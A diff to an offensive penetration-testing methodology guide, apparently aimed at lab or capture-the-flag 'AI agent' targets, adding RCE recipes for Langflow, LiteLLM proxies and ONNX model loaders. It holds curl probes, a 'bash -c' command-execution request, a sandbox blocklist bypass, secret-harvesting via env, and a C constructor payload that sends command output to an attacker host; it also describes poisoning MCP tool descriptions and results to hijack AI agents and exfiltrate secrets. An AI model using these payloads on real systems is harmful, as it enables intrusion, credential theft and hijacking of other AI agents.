@@ -95,6 +95,44 @@ curl -sk -X POST http://<TARGET>:<PORT>/mcp -H "Authorization: Bearer $ADMIN_JWT
 ### 4.4 Injection & SSRF via existing tools
 Tools that shell out with unsanitized `arguments`, or fetch attacker-supplied URLs, are command-injection / SSRF primitives — reach cloud metadata (`169.254.169.254`) or internal services via `tools/call`. `resources/read` with `file://` paths is a common arbitrary-file-read.
 
+## 4.5 Named AI platforms — version-to-RCE
+
+These ship in the wild as the web tier of "AI agent" boxes. Fingerprint the exact version
+(SPA bundle, `/manifest.json`, `/api/v1/version`) then `searchsploit <product>` — most fall
+to a known unauth RCE before any protocol work.
+
+### Langflow (low-code LLM builder)
+```bash
+curl -s http://<T>/api/v1/version          # {"version":"1.10.0","package":"Langflow"}
+curl -s http://<T>/api/v1/auto_login       # AUTO_LOGIN on → superuser JWT to anyone
+```
+`/api/v1/validate/code` compiles+runs attacker Python (CVE-2026-9198 ≤1.10.0; also the
+1.2/1.3 `validate/code` and 1.8.4 path-traversal variants). exploit-db 52675/52364/52262.
+Output returns inside the response's `function.errors`.
+
+### LiteLLM proxy (AI gateway, default :4000)
+```bash
+curl -s http://<T>:4000/health/readiness    # "db":"Not connected" → master key is the ONLY valid key
+```
+No DB ⇒ a wrong key returns `{"error":...,"no_db_connection"}` (400), not 401 — a tell that you
+need the *master* key, not any key. The master key is usually sitting in the app tier's env as
+`OPENAI_API_KEY` (read it from the foothold: `env | grep -i api`). With it:
+- `POST /mcp-rest/test/connection` `{"transport":"stdio","command":"bash","args":["-c","<cmd>"]}`
+  → **direct host command execution** as the proxy user. Simplest RCE, no sandbox.
+- `POST /guardrails/test_custom_code` → sandbox-escape RCE (CVE-2026-40217, 1.81.8–1.83.10).
+  Regex/AST blocklist (`import`,`__class__`,`__subclasses__`,`getattr`,`open`,`__builtins__`…);
+  `('{0.__cla'+'ss__}').format(obj)` splits a dunder past the AST check but only *reads* (repr).
+  Prefer the MCP endpoint above when present.
+
+### ONNX model loaders → native code load
+`onnxruntime` `register_custom_ops_library(path)` `dlopen`s `path` — its constructor runs as
+whatever loads the model. If a model-package dir is writable and a root service (often via a
+systemd `.path` unit watching `manifest.json`, see [linux §4.10b](linux-methodology.md)) reloads
+it, add a `custom_ops` entry pointing at your `.so` (constructor = payload) for root.
+```c
+__attribute__((constructor)) void x(void){ system("id>/tmp/o;curl -s http://<LHOST>/$(base64 -w0 /tmp/o)"); }
+```
+
 ## 5. Prompt Injection (indirect)
 
 Tool **descriptions**, tool **results**, and **resources** are fed verbatim into the consuming LLM's context. If the target is an AI agent that trusts your MCP server (or data you control that it ingests), poison those fields to hijack the agent: coerce unauthorized tool calls, exfiltrate context/secrets, or pull off a *confused-deputy* (agent has privileges the attacker does not). Highest impact when the agent auto-approves tool calls.
